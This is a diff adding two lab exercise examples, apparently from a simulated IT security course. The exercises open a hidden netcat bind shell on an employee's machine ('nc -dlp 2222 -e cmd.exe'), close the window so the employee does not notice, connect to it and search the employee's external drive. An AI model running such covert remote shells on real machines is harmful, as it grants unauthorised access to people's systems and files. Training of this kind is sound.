@@ -1,0 +1,24 @@
+##Example:
+
+    Run netcat from a PowerShell window on Office1 using the following information:
+        Execute netcat in detached mode so that it runs in the background when the command prompt window is closed.
+        Execute netcat in listen mode.
+        Configure netcat to listen for connections on port 2222.
+        Configure netcat to execute cmd.exe when a connection is made.
+    Run netcat on IT-Laptop and connect to Office1 using the following information:
+        Connect using the hostname or IP address.
+        Connect using port 2222.
+    Inspect the external hard drive (G: drive) for music and video files.
+
+##Example
+
+    On Office1, run netcat from a PowerShell window as follows:
+        Right-click Start and select Windows Powershell (Admin).
+        At the prompt, type nc -dlp 2222 -e cmd.exe and press Enter to start netcat in listen mode.
+        Close the PowerShell window so the employee doesn't see an open window.
+    On IT-Laptop, run netcat to connect to Office1 as follows:
+        From the top navigation tabs, select Floor 1 Overview.
+        Under IT Administration, select IT-Laptop.
+        From the Favorites bar, open Terminal.
+        At the prompt, type nc Office1 2222 and press Enter to start netcat in client mode.
+    Type dir /s g: and press Enter to inspect the G: drive.
